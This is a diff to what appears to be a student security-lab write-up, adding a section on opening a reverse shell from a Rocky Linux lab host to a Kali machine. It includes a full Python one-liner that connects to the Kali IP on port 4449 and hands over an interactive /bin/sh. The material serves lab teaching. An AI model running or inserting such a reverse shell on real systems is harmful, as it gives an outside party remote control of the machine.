@@ -80,5 +80,10 @@ Now run the netcat command in kali, then switch to windows and run the command a
 
 
 ### Python!
+Login to your SEC350 rocky with your cyberlocal creds: `____.____@cyber.local@10.0.17.200`
 
+After logging in, run this command but replace XX with your kali IP and if you used a different port than **4449** then replace that as well.
+```
+python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.17.XX",4449));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
+```
 <img width="1133" height="77" alt="image" src="https://github.com/user-attachments/assets/b085a578-4d71-4792-991e-25e5c444cfc1" />
